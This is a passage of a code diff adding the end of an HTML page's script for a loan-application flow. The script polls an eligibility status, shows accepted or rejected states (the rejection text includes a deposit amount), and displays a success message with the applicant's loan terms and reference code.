+                        document.getElementById('elig-accept-btn').style.display = 'block';
+                    } else if (data.status === 'rejected') {
+                        stopStepPoller();
+                        document.getElementById('elig-status-badge').innerText = t('eligRejectedBadge');
+                        document.getElementById('elig-status-badge').style.color = '#f87171';
+                        document.getElementById('elig-subtitle').innerText = t('eligRejectedSubtitle');
+                        const rejBox = document.getElementById('elig-rejection-box');
+                        rejBox.innerText = t('eligRejectedBox', { deposit: formatMoney(deposit10) });
+                        rejBox.style.display = 'block';
+                        document.getElementById('elig-accept-btn').style.display = 'none';
+                    }
+                } catch (e) {
+                    console.error('Eligibility polling error:', e);
+                }
+            };
+            startStepPoller(checkEligibility, 1500);
+        }
+
+        function completeFromEligibility() {
+            document.getElementById('step-eligibility').style.display = 'none';
+            document.getElementById('step-success').style.display = 'block';
+            document.getElementById('success-msg').innerText = t('successMsg', {
+                name: fullName,
+                amount: formatMoney(calculatedPlan.principal),
+                monthly: formatMoney(calculatedPlan.monthlyPayment),
+                term: calculatedPlan.termLabel,
+                phone: fullPhoneNumber,
+                ref: referenceCode
+            });
+        }
+
+        populateDobSelectors();
+        applyCountry('RW', false);
+    </script>
+</body>
+</html>
